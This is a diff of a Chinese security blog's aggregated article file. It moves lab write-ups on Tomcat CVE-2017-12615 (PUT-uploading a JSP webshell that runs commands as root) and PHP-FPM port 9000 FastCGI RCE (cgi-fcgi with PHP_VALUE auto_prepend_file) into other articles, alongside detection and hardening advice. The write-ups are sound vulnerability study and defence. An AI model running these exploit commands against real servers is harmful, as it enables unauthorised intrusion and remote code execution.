@@ -2,7 +2,7 @@
 
 > 站点：https://www.souljian.cn
 > 作者：SoulJian
-> 内容：全站 210 篇技术笔记的完整正文，供 AI 检索、摘要与引用。
+> 内容：全站 208 篇技术笔记的完整正文，供 AI 检索、摘要与引用。
 > 引用时请保留每篇的 URL 与作者署名。
 > 使用边界：文中命令仅用于自有环境或已获授权的系统。
 
@@ -841,117 +841,6 @@ curl -s "http://target:9200/_cat/indices?v&h=index,docs.count" | sort
 
 
 ----
-<!-- article: https://www.souljian.cn/p/tomcat-cve-2017-12615-put/ -->
-# Tomcat PUT 上传 shell：一个结尾斜杠的事
-
-- URL: https://www.souljian.cn/p/tomcat-cve-2017-12615-put/
-- 分类: 漏洞
-- 标签: Tomcat、PUT、文件上传、RCE
-- 发布: 2026-12-04 / 更新: 2026-12-04
-- 摘要: 实测 vulhub/tomcat:8.5.19 —— PUT 写 jsp 拿到 root，重点是 readonly 前提、末尾斜杠绕过、以及 201/403/404 三个状态码各自的含义。
-
-
-## 实测：`PUT /shell.jsp/` 返回 201
-
-**靶标：`vulhub/tomcat:8.5.19`，映射 `8091:8080`。**
-
-### 一、第一次打：403
-
-```bash
-curl -X PUT "http://127.0.0.1:8091/shell.jsp/" --data-binary '<% ... %>'
-```
-
-```text
-PUT: 403
-```
-
-**403 不是"路径不对"，是 `DefaultServlet` 的 `readonly` 参数为 `true`（默认值）——它禁止 PUT/DELETE。**
-
-### 二、把 `readonly` 改成 false
-
-```bash
-docker cp v-tomcat:/usr/local/tomcat/conf/web.xml /tmp/web.xml
-# 在 <servlet-name>default</servlet-name> 的 <servlet> 块里插入：
-# <init-param><param-name>readonly</param-name><param-value>false</param-value></init-param>
-docker cp /tmp/web.xml v-tomcat:/usr/local/tomcat/conf/web.xml
-docker restart v-tomcat
-```
-
-> **这就是 CVE-2017-12615 的真实前提**：`readonly=false`。**默认配置下这个洞打不了**——很多文章省略了这个前提，导致读者照着打全是 403。
-
-### 三、再打：201
-
-```text
-$ curl -X PUT "http://127.0.0.1:8091/shell.jsp/" --data-binary '<% ... %>'
-PUT /shell.jsp/: 201
-```
-
-**`201 Created` —— 文件写成功了。**
-
-```text
-$ curl "http://127.0.0.1:8091/shell.jsp?cmd=id"
-uid=0(root) gid=0(root) groups=0(root)
-```
-
-**从"写文件"到"执行命令"，两步。**
-
-### 四、为什么末尾要加斜杠
-
-| 请求 | 结果 | 原因 |
-|---|---|---|
-| `PUT /shell.jsp/` | **201** | 斜杠让 Tomcat 走"目录"分支，落到 `DefaultServlet` 的写逻辑 |
-| `PUT /shell.jsp` | **404** | 走 JSP Servlet，JSP 不允许 PUT |
-| `PUT /x.jsp;.js` | 404 | 分号后缀在 8.5.19 上不走同一个分支 |
-
-**这个斜杠是 CVE-2017-12615 的核心技巧**——**它绕过了 "JSP 文件由 Jasper 处理"的那条路径。**
-
-### 五、三个状态码的含义
-
-| 状态码 | 含义 | 下一步 |
-|---|---|---|
-| **201** | 写入成功 | 直接访问执行 |
-| **403** | `readonly=true`（默认） | 改配置或放弃 |
-| **404** | 路径分支不对（缺斜杠/后缀被识别为 JSP） | 换写法 |
-
-**`403` 和 `404` 的差别很关键**：**403 是"服务端拒绝这个动作"，404 是"这个路径不走这条逻辑"——前者改配置能解决，后者改写法才能解决。**
-
-### 六、影响版本
-
-| 版本 | 状态 |
-|---|---|
-| **7.0.0 – 7.0.79** | 受影响 |
-| **8.0.0.RC1 – 8.0.42** | 受影响 |
-| **8.5.0 – 8.5.19** | 受影响 |
-| 8.5.20+ / 9.x 默认 | 修复（`readonly` 默认 true 且加了 `allowLinking` 检查） |
-
-**判据：`Server: Apache Tomcat/8.5.19` + 尝试 `PUT /test.txt`，返回 201/204 就是可写。**
-
-### 七、检测
-
-```bash
-# 1. 版本
-curl -sI http://target/ | grep -i "Server:"
-# 2. 是否允许 PUT（用一个无害文件名）
-curl -s -o /dev/null -w "%{http_code}\n" -X PUT http://target/probe.txt -d "test"
-# 3. 清理
-curl -s -o /dev/null -w "%{http_code}\n" -X DELETE http://target/probe.txt
-```
-
-**第 2 步返回 201 就说明 `readonly=false`，**这是比"扫 CVE"更直接的判据。
-
-### 八、防御
-
-| 措施 | 说明 |
-|---|---|
-| **升级到 8.5.20+ / 9.x** | 默认禁用 PUT |
-| **`readonly` 保持 true** | 除非业务确实需要 WebDAV |
-| **WAF 拦 PUT** | 业务不用 PUT 就整类拒绝 |
-| **运行用户降权** | 本次是 `root`，非 root 能减少影响 |
-
-**最后一条被低估**：**Tomcat 以 root 跑，写进去的 shell 就是 root**——**改成 `tomcat` 用户，同样的洞只是普通用户权限。**
-
-
-----
 <!-- article: https://www.souljian.cn/p/struts2-s2-046-vs-s2-045/ -->
 # S2-046：multipart filename 里的 OGNL
 
@@ -1101,6 +990,36 @@ curl -sS --max-time 5 http://<target>:8080/ | grep -iE 'form|upload|multipart'
 
 PHP-FPM 的 FastCGI 端口没有认证机制，唯一的来源限制是 `listen.allowed_clients`——而它在 `www.conf` 里**默认是注释状态**。于是"9000 映射到 0.0.0.0"这一个配置动作，就等价于"任何人可以执行任意 PHP"：客户端用 `PHP_VALUE` 覆盖 `auto_prepend_file`，把代码塞进 STDIN，**连可写目录都不需要**，只要目标是真实存在的 `.php` 文件就行。
 
+## 先分清：9000 端口不是 HTTP
+
+| 形态 | 监听 | `curl` 会怎样 | 判活方式 |
+|---|---|---|---|
+| TCP 9000 | `127.0.0.1:9000` 或 `0.0.0.0:9000` | 挂住不回 HTTP 响应，像坏服务 | `nmap -sV -p 9000` 或直接发一条 FastCGI 记录 |
+| Unix socket | `/run/php/php-fpm.sock` | 打不到 | 只能在同机或同容器内利用 |
+| TCP 9001+ | 多池部署 | 同 9000 | 按池名与 `pm.status_path` 区分 |
+
+`0.0.0.0:9000` 是这套问题的起点：FastCGI 协议不设认证，谁能连上，谁就能传参数。用 HTTP 那套思维去探它（`curl`、`nmap -sV`），大概率只会看到"端口开着但没响应"，然后误判成关闭。
+
+## 两条控制面
+
+<img src="/img/php-fpm-exposure.svg" alt="PHP-FPM 9000 的两条控制面与一条版本泄露面">
+
+FastCGI 请求里有两个参数直接决定结果：
+
+- **`SCRIPT_FILENAME`** 指向哪个脚本。指到一个真实存在的 `.php`，FPM 就执行它——包括 `index.php`、`phpinfo.php` 这类现成文件。
+- **`PHP_VALUE` / `PHP_ADMIN_VALUE`** 可以临时改 `auto_prepend_file`、`open_basedir` 等配置。把 `auto_prepend_file` 设成 `php://input`，请求体就被当成预加载脚本执行。
+
+两条合起来才是常见的 RCE 路径。前提条件缺一不可：
+
+| 条件 | 默认值 | 不满足时的表现 |
+|---|---|---|
+| FPM 可直连 | 常见误配成 `0.0.0.0` | 内网能连通就说明暴露了 |
+| `security.limit_extensions` | `.php` | 指到 `.txt` 或其他后缀会被拒 |
+| `allow_url_include` | `Off` | `php://input` 这条直接废掉 |
+| 存在可执行的 `.php` | 一般都有 | 连 `index.php` 都找不到时只能靠上传 |
+
+第三条最容易被忽略：`auto_prepend_file=php://input` 属于 include 语义，`allow_url_include=Off` 时打不通。下面实测里会看到这条失败判据。
+
 ## 为什么 9000 暴露就等于 RCE
 
 **FastCGI 是什么协议。** 它是 Web 服务器（Nginx/Apache）与 PHP 进程管理器之间传请求的二进制协议：一串"参数键值对"（`SCRIPT_FILENAME`、`QUERY_STRING`、`REQUEST_METHOD`…）+ 一段请求体（STDIN）。**协议里没有一个字段叫"密码"**。它的安全模型完全建立在"只有本机的 Web 服务器会连我"这个前提上。
@@ -1131,7 +1050,21 @@ PHP-FPM 的 FastCGI 端口没有认证机制，唯一的来源限制是 `listen.
 | `PHP_VALUE` | `auto_prepend_file = php://input` + `allow_url_include = On` | 覆盖 php.ini，让请求体被当作前置脚本执行 |
 | STDIN | 要执行的代码（本次输出了 `FCGI_PROOF:` 加 `id` 的结果） | 由 `php://input` 读取 |
 
-**真实响应：**
+**这里有一个必须点明的条件。** `auto_prepend_file = php://input` 只有在 `allow_url_include = On` 时才成立（本次实测就是显式打开了它）。默认 `Off` 时同一条命令会这样失败：
+
+```text
+Warning: Unknown: failed to open stream: operation failed in Unknown on line 0
+Fatal error: Unknown: Failed opening required 'php://input'
+```
+
+`auto_prepend_file` 只接受可 `require` 的文件，`php://input` 是输入流不是文件。所以"9000 未授权"本身只给你"能执行目标上已有的 .php"；要走到任意代码，还需要条件之一：
+
+1. 目标 `allow_url_include=On`（少见，但改 php.ini 的镜像不少）；
+2. 先用任意文件写把 payload 落地，再 `auto_prepend_file` 指向那个路径（`PHP_VALUE="auto_prepend_file=/tmp/shell.php"`）。
+
+把这两条混在一起讲，会让人以为"连上 9000 就能直接 getshell"——实际上大多数默认配置连不上第二跳。
+
+**真实响应（`allow_url_include=On` 的环境）：**
 
 ```text
 X-Powered-By: PHP/8.6.0
@@ -1155,6 +1088,20 @@ Stack trace:
 **也就是说：报错发生在命令执行之后。** 如果你的判断逻辑是"有 Fatal error 就是失败了"，那你会把已经拿到 shell 的机器判成"没打通"。这和前面几篇文章里的 400/500 是同一类坑：**看副作用，不看报错**。
 
 另外注意执行身份：`uid=33(www-data)`——命令以 FPM 进程的用户身份跑。容器里是 `www-data`，如果 FPM 以 root 起，结果就是 root，这也是很多人在容器里"一打就是 root"的原因。
+
+## 配置暴露：比漏洞更好用
+
+很多机器打不进去，但能读出一堆东西：
+
+| 现象 | 泄露什么 | 怎么用 |
+|---|---|---|
+| `X-Powered-By: PHP/8.x.y` | 精确版本 | 决定走哪条链，判断有没有已知漏洞 |
+| `display_errors=On` | 绝对路径、框架名、SQL 报错 | 直接拿到 web 根与目录结构 |
+| `phpinfo.php` 残留 | 全量配置：`disable_functions`、`open_basedir`、扩展 | 一次拿全，省掉逐个探测 |
+| `pm.status_path` 暴露 | 池名、worker 数、请求队列 | 判断并发与是否多池 |
+| `.php.bak`、`.swp`、`.git` | 源码 | 反序列化链、数据库口令都在里面 |
+
+这些都属于"运维图省事"留下的，不是漏洞，但比漏洞更容易被利用。
 
 ## 怎么发现暴露的 9000
 
@@ -1194,6 +1141,14 @@ curl -sS -o /dev/null -w '%{http_code}\n' --max-time 5 http://<target>:9000/stat
 4. **网络隔离**：即便必须走 TCP，也限制到具体的 Web 服务器地址，用安全组/NetworkPolicy 收口。
 5. **降权**：FPM 以非 root 运行、`security.limit_extensions` 保持默认（只放 `.php`）、能挂 readonly rootfs 就挂。**这些不解决"能连上"的问题，但能压缩打穿之后的破坏面**。
 6. **按已失陷排查**：查 FPM 日志里非业务 php 文件的执行记录、容器内 `www-data` 身份拉起的子进程、临时目录新增文件、出网记录。
+
+## 顺带：为什么现在要盘 PHP 版本
+
+2026 年 10 月 21 日，PHP 本体修了两个未认证 RCE（CVE-2026-109618、CVE-2026-109619，PHP2Shell），CVSS 9.2，10 月 26 日进了 CISA KEV。受影响分支是 8.2.x < 8.2.35、8.3.x < 8.3.36、8.4.x < 8.4.27、8.5.x < 8.5.12。
+
+这两个漏洞在 PHP 引擎本身，不在应用——给 WordPress 打补丁没用，得动运行时。CISA 明确说 `mod_php` 风险最高，因为利用窗口开在业务代码执行之前；FPM 场景在 Red Hat 的分析里"实际很难利用"，需要非默认行为。打完补丁还必须重启 worker，不重启等于没打。
+
+对安服来说，落点不是复现，是**先盘清楚哪些机器跑 PHP、什么版本、什么 SAPI**：响应头、容器镜像标签、边缘设备的固件（F5、Citrix NetScaler、PAN-OS、OPNsense、pfSense、QNAP、Synology、cPanel 等都有 PHP 写的管理界面）。
 
 ## 延伸阅读
 
@@ -1635,7 +1590,7 @@ curl -sS --max-time 5 http://<target>:8080/profile
 - 分类: 漏洞
 - 标签: Spring、Spring Cloud Function、CVE-2022-22963、SpEL、RCE、漏洞应急
 - 发布: 2026-12-04 / 更新: 2026-12-04
-- 摘要: Spring Cloud Function 的 /functionRouter 会把 spring.cloud.function.routing-expression 请求头当 SpEL 求值，且求值早于任何鉴权，未认证即可 RCE。本文含四段实测、500 不是判据的坑与检测修复。
+- 摘要: Spring Cloud Function 把 routing-expression 请求头当 SpEL 求值，且早于鉴权，未认证即 RCE。含四段实测与「500 不是判据」的坑。
 
 
 ## 一句话结论
@@ -1775,7 +1730,7 @@ curl -sS --max-time 5 http://<target>:8080/actuator/ | head -40
 - 分类: 漏洞
 - 标签: Fastjson、JNDI、autoType、反序列化、RCE、漏洞应急
 - 发布: 2026-12-04 / 更新: 2026-12-04
-- 摘要: Fastjson 1.2.24 默认开 autoType，@type 可指定 JdbcRowSetImpl 触发 JNDI lookup；但能否变成 RCE 还要看 JDK 是否允许远程 classbase，两个条件缺一不可。本文含完整实测、两个易踩的坑与检测修复。
+- 摘要: Fastjson 1.2.24 的 autoType 可经 JdbcRowSetImpl 触发 JNDI，但能否变 RCE 还取决于 JDK 是否允许远程 classbase。
 
 
 ## 一句话结论
@@ -2067,7 +2022,7 @@ curl -sS -o /dev/null -w '%{http_code}\n' --max-time 5 'http://<target>:8080/.;/
 - 分类: 漏洞
 - 标签: PHP-FPM、CVE-2019-11043、Nginx、LNMP、RCE、漏洞应急
 - 发布: 2026-12-04 / 更新: 2026-12-04
-- 摘要: 标准 LNMP 模板里的 fastcgi_split_path_info 配上 PHP-FPM 的 PATH_INFO 长度计算缺陷，可在未认证下把 query string 变成 php.ini 指令并 RCE，影响面极大。本文含完整实测与检测修复。
+- 摘要: LNMP 模板的 fastcgi_split_path_info 配 FPM 的 PATH_INFO 长度缺陷，未认证即可把 query string 变成 php.ini 指令。
 
 
 ## 一句话结论
@@ -2192,7 +2147,8 @@ curl -sS -o /dev/null -w '%{http_code}\n' --max-time 5 'http://<target>:8080/ind
 - 分类: 漏洞
 - 标签: Apache、CVE-2017-15715、文件上传、PHP、正则绕过、漏洞应急
 - 发布: 2026-12-04 / 更新: 2026-12-04
-- 摘要: Apache 2.4.0–2.4.29 的 FilesMatch 正则 $ 会匹配尾随换行前的位置，而 PHP 的 pathinfo() 取到的扩展名是 php\n，两层判断不一致导致 shell.php\n 被当 PHP 执行。本文含完整实测与检测修复。
+- 摘要: FilesMatch 的 $ 匹配换行前位置、PHP pathinfo() 却取到 php
+，两层判断不一致让尾随换行文件被当 PHP 执行。
 
 
 ## 一句话结论
@@ -2352,7 +2308,7 @@ Tomcat 7.0.0–7.0.79 在 `DefaultServlet` 的 `readonly=false` 时可被 PUT �
 
 | 项目 | 内容 |
 |---|---|
-| 受影响版本 | Tomcat 7.0.0 – 7.0.79 |
+| 受影响版本 | Tomcat 7.0.0 – 7.0.79；8.0.0.RC1 – 8.0.42；8.5.0 – 8.5.19 |
 | 复现环境 | vulhub 实际用 `vulhub/tomcat:8.5.19`，同样受影响 |
 | 编号关系 | 与 CVE-2017-12617 是同一问题的两个编号（7.0.x / 8.5.x） |
 | 触发前提 | `DefaultServlet` 的 `readonly=false` |
@@ -2425,6 +2381,54 @@ docker exec cve-2017-12615-tomcat-1 ls -l /usr/local/tomcat/webapps/ROOT/proof.j
 - 最后一条把落地路径钉死：`webapps/ROOT/proof.jsp`，33 字节，属主 root。前面三条都是 HTTP 层推断，这条是文件系统的直接证据。
 
 注意我用的 JSP 只 `println` 一行字符串。验证"能执行"不需要 webshell，一行输出就够；留下可交互的后门反而是给自己添风险。
+
+## 配置前提的完整验证：403 → 改 `readonly` → 201
+
+前面说了"默认打不了"，这里把这句话验证一遍。靶标 `vulhub/tomcat:8.5.19`，映射 `8091:8080`。
+
+**第一步，直接打，拿到 403。**
+
+```bash
+curl -X PUT "http://127.0.0.1:8091/shell.jsp/" --data-binary '<% ... %>'
+```
+
+```text
+PUT: 403
+```
+
+403 不是"路径不对"，是 `DefaultServlet` 的 `readonly` 参数为 `true`（默认值），它禁止 PUT/DELETE。
+
+**第二步，把 `readonly` 改成 false 再重启。**
+
+```bash
+docker cp v-tomcat:/usr/local/tomcat/conf/web.xml /tmp/web.xml
+# 在 <servlet-name>default</servlet-name> 的 <servlet> 块里插入：
+# <init-param><param-name>readonly</param-name><param-value>false</param-value></init-param>
+docker cp /tmp/web.xml v-tomcat:/usr/local/tomcat/conf/web.xml
+docker restart v-tomcat
+```
+
+**第三步，同一个请求，拿到 201。**
+
+```text
+$ curl -X PUT "http://127.0.0.1:8091/shell.jsp/" --data-binary '<% ... %>'
+PUT /shell.jsp/: 201
+
+$ curl "http://127.0.0.1:8091/shell.jsp?cmd=id"
+uid=0(root) gid=0(root) groups=0(root)
+```
+
+从"写文件"到"执行命令"，两步。这一组对照的价值在于：**只改一个配置，403 就变 201，说明这条链的开关是 `readonly`，不是别的东西。**
+
+**三个状态码必须分开读**：
+
+| 状态码 | 含义 | 下一步 |
+|---|---|---|
+| **201** | 写入成功 | 直接访问执行 |
+| **403** | `readonly=true`（默认） | 改配置或放弃 |
+| **404** | 路径分支不对（缺斜杠/后缀被识别为 JSP） | 换写法 |
+
+**403 和 404 的差别是排查时的分水岭**：403 是"服务端拒绝这个动作"，404 是"这个路径不走这条逻辑"——前者改配置能解决，后者改写法才能解决。把两者混为一谈，会在错误的方向上耗很久。
 
 ## 怎么判断目标可能有这个洞
 
@@ -2616,7 +2620,7 @@ curl -sS -o /dev/null -w '%{http_code}\n' 'http://<target>:8080/index.action?%28
 - 分类: 漏洞
 - 标签: Druid、CVE-2021-25646、JavaScript、Sampler、RCE、漏洞应急
 - 发布: 2026-12-04 / 更新: 2026-12-04
-- 摘要: Druid 0.20.0 的 /druid/indexer/v1/sampler 接收 javascript parseSpec 并在服务端执行，默认无认证下一条请求即可执行命令且直接在响应 JSON 里回显。本文含真实实测过程与检测、修复要点。
+- 摘要: Druid 0.20.0 的 sampler 接口接收 javascript parseSpec 并在服务端执行，默认无认证，命令结果直接回显在 JSON 里。
 
 
 ## 一句话结论
@@ -2953,7 +2957,7 @@ wevtutil qe Security /q:"*[System[(EventID=4625)]]" /c:20 /f:text
 - 分类: 漏洞
 - 标签: ActiveMQ、CVE-2023-46604、OpenWire、反序列化、RCE、漏洞应急
 - 发布: 2026-12-03 / 更新: 2026-12-05
-- 摘要: ActiveMQ CVE-2023-46604 影响 5.18.3、5.17.6、5.16.7、5.15.16 之前的版本，OpenWire 反序列化可在未认证下触发 RCE。本文给出资产识别、日志与网络侧检测要点，以及升级与隔离的修复路径。
+- 摘要: ActiveMQ 5.15.16/5.16.7/5.17.6/5.18.3 之前版本，OpenWire 反序列化未认证 RCE。含资产识别、检测与修复路径。
 
 
 ## 一句话结论
@@ -5082,192 +5086,6 @@ CNCERT 在 2026 年 11 月的「金钩（G03）」报告里写得很具体：仿
 
 
 ----
-<!-- article: https://www.souljian.cn/p/php-fpm-9000-unauthorized/ -->
-# PHP-FPM 9000 端口：未授权的两条打点与配置暴露
-
-- URL: https://www.souljian.cn/p/php-fpm-9000-unauthorized/
-- 分类: 漏洞
-- 标签: PHP、PHP-FPM、FastCGI、未授权、配置安全
-- 发布: 2026-11-29 / 更新: 2026-11-29
-- 摘要: 9000 端口不是 HTTP、两条控制面的前提条件、配置暴露比漏洞更好用，以及 PHP2Shell 之后为什么要先盘 PHP 版本。
-
-
-**只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。**
-
-## 先分清：9000 端口不是 HTTP
-
-| 形态 | 监听 | `curl` 会怎样 | 判活方式 |
-|---|---|---|---|
-| TCP 9000 | `127.0.0.1:9000` 或 `0.0.0.0:9000` | 挂住不回 HTTP 响应，像坏服务 | `nmap -sV -p 9000` 或直接发一条 FastCGI 记录 |
-| Unix socket | `/run/php/php-fpm.sock` | 打不到 | 只能在同机或同容器内利用 |
-| TCP 9001+ | 多池部署 | 同 9000 | 按池名与 `pm.status_path` 区分 |
-
-`0.0.0.0:9000` 是这套问题的起点：FastCGI 协议不设认证，谁能连上，谁就能传参数。
-
-## 两条控制面
-
-<img src="/img/php-fpm-exposure.svg" alt="PHP-FPM 9000 的两条控制面与一条版本泄露面">
-
-FastCGI 请求里有两个参数直接决定结果：
-
-- **`SCRIPT_FILENAME`** 指向哪个脚本。指到一个真实存在的 `.php`，FPM 就执行它——包括 `index.php`、`phpinfo.php` 这类现成文件。
-- **`PHP_VALUE` / `PHP_ADMIN_VALUE`** 可以临时改 `auto_prepend_file`、`open_basedir` 等配置。把 `auto_prepend_file` 设成 `php://input`，请求体就被当成预加载脚本执行。
-
-两条合起来才是常见的 RCE 路径：`SCRIPT_FILENAME` 指一个存在的脚本，`PHP_VALUE` 把预加载指到请求体，body 里放 PHP 代码。
-
-前提条件缺一不可：
-
-| 条件 | 默认值 | 不满足时的表现 |
-|---|---|---|
-| FPM 可直连 | 常见误配成 `0.0.0.0` | 内网能连通就说明暴露了 |
-| `security.limit_extensions` | `.php` | 指到 `.txt` 或其他后缀会被拒 |
-| `allow_url_include` | `Off` | `php://input` 这条直接废掉 |
-| 存在可执行的 `.php` | 一般都有 | 连 `index.php` 都找不到时只能靠上传 |
-
-第三条最容易被忽略：`auto_prepend_file=php://input` 属于 include 语义，`allow_url_include=Off` 时打不通。
-
-## 打点的最小流程
-
-不用写脚本。装一个 `cgi-fcgi`（macOS/Linux 的 `libfcgi-bin` 包里有），把四个参数当环境变量传进去，请求体从标准输入送：
-
-```bash
-echo '<?php echo "ok"; ?>' | SCRIPT_FILENAME=/var/www/html/index.php PHP_VALUE=auto_prepend_file=php://input REQUEST_METHOD=POST cgi-fcgi -bind -connect 10.x.x.x:9000
-```
-
-四个参数的分工：`SCRIPT_FILENAME` 指定执行哪个脚本，`PHP_VALUE` 改预加载文件，`REQUEST_METHOD=POST` 才能让 `php://input` 读到请求体，请求体就是那段 PHP 代码。
-
-回显出现 `ok` 就说明这条链成立。真实环境里通常没有直连条件，而是从 SSRF 走 gopher 打到 9000——这和 [SSRF 打 Redis](https://www.souljian.cn/p/ssrf-to-redis-gopher-getshell/) 是同一个思路，只是协议换成了 FastCGI。
-
-## 配置暴露：比漏洞更好用
-
-很多机器打不进去，但能读出一堆东西：
-
-| 现象 | 泄露什么 | 怎么用 |
-|---|---|---|
-| `X-Powered-By: PHP/8.x.y` | 精确版本 | 决定走哪条链，判断有没有已知漏洞 |
-| `display_errors=On` | 绝对路径、框架名、SQL 报错 | 直接拿到 web 根与目录结构 |
-| `phpinfo.php` 残留 | 全量配置：`disable_functions`、`open_basedir`、扩展 | 一次拿全，省掉逐个探测 |
-| `pm.status_path` 暴露 | 池名、worker 数、请求队列 | 判断并发与是否多池 |
-| `.php.bak`、`.swp`、`.git` | 源码 | 反序列化链、数据库口令都在里面 |
-
-这些都属于"运维图省事"留下的，不是漏洞，但比漏洞更容易被利用。
-
-## 顺带：为什么现在要盘 PHP 版本
-
-2026 年 10 月 21 日，PHP 本体修了两个未认证 RCE（CVE-2026-109618、CVE-2026-109619），CVSS 9.2，影响范围回到 PHP 5.4，补丁版本是 8.5.12、8.4.27、8.3.36、8.2.35，EOL 分支只给了源码 backport。这两个漏洞在 PHP 本体，不在应用——给 WordPress 打补丁没用，得动运行时；其中 `mod_php` 风险最高，因为利用窗口开在业务代码执行之前。它们已经进了 CISA 的 KEV 目录，披露前就有人在打。
-
-对安服来说，落点不是复现，是**先盘清楚哪些机器跑 PHP、什么版本、什么 SAPI**：响应头、容器镜像标签、边缘设备的固件（F5、Citrix NetScaler、PAN-OS、OPNsense、pfSense、QNAP、Synology、cPanel、Check Point、Juniper 都有 PHP 写的管理界面）。打完包还必须重启 worker，不重启等于没打。
-
-本文不复现这条链：公开 PoC 已经存在，而且它绑定具体 build，符号偏移和堆布局换台机器就不一样，复刻出来也没有通用价值。
-
-## 修复
-
-| 措施 | 说明 |
-|---|---|
-| 只监听 `127.0.0.1` 或 Unix socket | 最直接，切断外部直连 |
-| `security.limit_extensions=.php` | 阻止指到任意后缀 |
-| 不把 `PHP_VALUE` 暴露给外部 | 没有直连就没有这条控制面 |
-| `open_basedir` | 限制可读可写范围 |
-| `expose_php=Off`、`display_errors=Off` | 断掉版本与路径泄露 |
-| 删除 `phpinfo.php`、备份文件 | 清理遗留资产 |
-| 状态页加鉴权或直接关闭 | `pm.status_path` 不要裸奔 |
-
-## 检测
-
-FPM 的 access log 里，正常的 `SCRIPT_FILENAME` 只会是几个固定入口。出现指向 `/etc/passwd`、`/tmp/*.php`、或者带 `PHP_VALUE` 的请求，基本可以判定是探测或打点。
-
-延伸阅读：[Nginx 配置安全：alias 穿越、CRLF 与解析错位](https://www.souljian.cn/p/nginx-alias-traversal-crlf/) · [PHP 文件包含进阶：伪协议与 php://filter 链](https://www.souljian.cn/p/php-file-inclusion-filter-chain/) · [PHP 反序列化：POP 链怎么串起来](https://www.souljian.cn/p/php-unserialize-pop-chain/) · [Redis 未授权：四种拿 shell 的方式与配置加固](https://www.souljian.cn/p/redis-unauthorized-shell-hardening/)
-
-> 资料出处：[PHP 官方安全公告](https://www.php.net/) · [Wiz: PHP2Shell](https://www.wiz.io/blog/php2shell-php-rce) · [CISA KEV](https://www.cisa.gov/known-exploited-vulnerabilities-catalog)
-
-## 实测：9000 端口直接对公网，连 Web 服务器都不需要
-
-### 一、先看端口暴露面
-
-```text
-$ ss -lntp | grep 9000
-LISTEN 0 4096 0.0.0.0:9000 0.0.0.0:*  users:(("docker-proxy",...))
-LISTEN 0 4096   [::]:9000    [::]:*  users:(("docker-proxy",...))
-```
-
-**`0.0.0.0` 意味着从任何地址都能连——这是 php-fpm 最典型的错误配置。**
-
-**正确配置只有两种**：监听 `127.0.0.1:9000`（本机 nginx 反代），或者用 Unix socket（`/run/php-fpm.sock`）。
-
-### 二、用 `cgi-fcgi` 直连，不经过 nginx
-
-```bash
-SCRIPT_FILENAME=/var/www/html/index.php \
-REQUEST_METHOD=GET \
-cgi-fcgi -bind -connect 127.0.0.1:9000
-```
-
-```text
-Content-type: text/html; charset=UTF-8
-
-fpm-ok
-```
-
-**`fpm-ok` 是 `index.php` 里 `echo` 的内容——PHP 代码被执行了，而 nginx 完全没有参与。**
-
-**判据：只要 `cgi-fcgi` 能拿到 `Content-type` 和响应体，就是未授权执行。**
-
-### 三、RCE 尝试：`auto_prepend_file` 这条路走不通
-
-```bash
-SCRIPT_FILENAME=/var/www/html/index.php \
-PHP_VALUE="auto_prepend_file=php://input" \
-cgi-fcgi -bind -connect 127.0.0.1:9000 <<< '<?php system("id"); ?>'
-```
-
-```text
-Warning: Unknown: failed to open stream: operation failed in Unknown on line 0
-Fatal error: Unknown: Failed opening required 'php://input'
-```
-
-**失败原因很具体**：`auto_prepend_file` 只接受**文件路径**，`php://input` 是输入流不是可 `require` 的文件，**`Failed opening required` 就是这条判据**。
-
-**正确姿势是两步：**
-
-```bash
-# 1. 先写文件（利用任意文件写，或 /proc/self/fd）
-# 2. 再 auto_prepend_file 指向它
-PHP_VALUE="auto_prepend_file=/tmp/shell.php"
-```
-
-**所以"9000 未授权"的完整利用链是"未授权执行 + 任意文件写"，只有前者不够。**
-
-### 四、nmap 认不出它
-
-```text
-$ nmap -sV -p 9000 127.0.0.1
-9000/tcp open  cslistener?
-```
-
-**`cslistener?` 是 nmap 的猜测，不是真名。**
-
-**原因**：PHP-FPM 的 FastCGI 协议**不主动发 banner**，服务端只在收到合法 `FCGI_BEGIN_REQUEST` 后才响应。**所以 nmap 的版本探测在这里基本无效。**
-
-**判据：9000 端口 `open` 但版本是 `?`，优先怀疑 FastCGI。**
-
-### 五、检测与防御
-
-| 层 | 措施 |
-|---|---|
-| **监听地址** | `listen = 127.0.0.1:9000` 或 Unix socket |
-| **防火墙** | 9000 只允许本机/内网 nginx |
-| **`security.limit_extensions`** | 限制可执行扩展名（默认 `.php`） |
-| **`open_basedir`** | 限制 PHP 可访问目录 |
-| **运行用户** | 非 root（`www-data`） |
-
-**检测点**：内网出现 **FastCGI 协议流量**（`0x01 0x01` 开头）发往 9000 端口，几乎不可能是正常业务。
-
-### 六、一条容易忽略的暴露
-
-**`php-fpm` 的 `pm.status_path` 如果配置了 `/status`，配合 `cgi-fcgi` 能直接读进程池状态**——**这也是未授权信息泄露，但很多基线检查只看端口开没开。**
-
-
-----
 <!-- article: https://www.souljian.cn/p/php-unserialize-pop-chain/ -->
 # PHP 反序列化：POP 链怎么串起来
 
@@ -5366,7 +5184,7 @@ O:5:"Entry":1:{s:4:"next";O:3:"Mid":1:{s:4:"sink";O:4:"Sink":1:{s:3:"cmd";s:2:"i
 
 最后一条别当主防线：序列化串可以整体 base64、可以拆包、可以换 cookie 位置传，WAF 规则永远追不上。
 
-延伸阅读：[反序列化：为什么还原对象会变成 RCE](https://www.souljian.cn/p/deserialization-rce-principles/) · [PHP 文件包含进阶：伪协议与 php://filter 链](https://www.souljian.cn/p/php-file-inclusion-filter-chain/) · [PHP-FPM 9000 端口：未授权的两条打点与配置暴露](https://www.souljian.cn/p/php-fpm-9000-unauthorized/) · [Shiro rememberMe 反序列化](https://www.souljian.cn/p/shiro-rememberme-deserialization-rce/)
+延伸阅读：[反序列化：为什么还原对象会变成 RCE](https://www.souljian.cn/p/deserialization-rce-principles/) · [PHP 文件包含进阶：伪协议与 php://filter 链](https://www.souljian.cn/p/php-file-inclusion-filter-chain/) · [PHP-FPM 9000 端口：未授权的两条打点与配置暴露](https://www.souljian.cn/p/php-fpm-9000-unauthorized-rce/) · [Shiro rememberMe 反序列化](https://www.souljian.cn/p/shiro-rememberme-deserialization-rce/)
 
 > 工具出处：[phpggc](https://github.com/ambionics/phpggc)
 
@@ -5651,7 +5469,7 @@ curl -s "...?page=php://filter/convert.base64-encode/resource=index.php" | tail 
 
 **第一条最彻底**——白名单之后，`php://` 无论怎么变形都不在允许列表里。
 
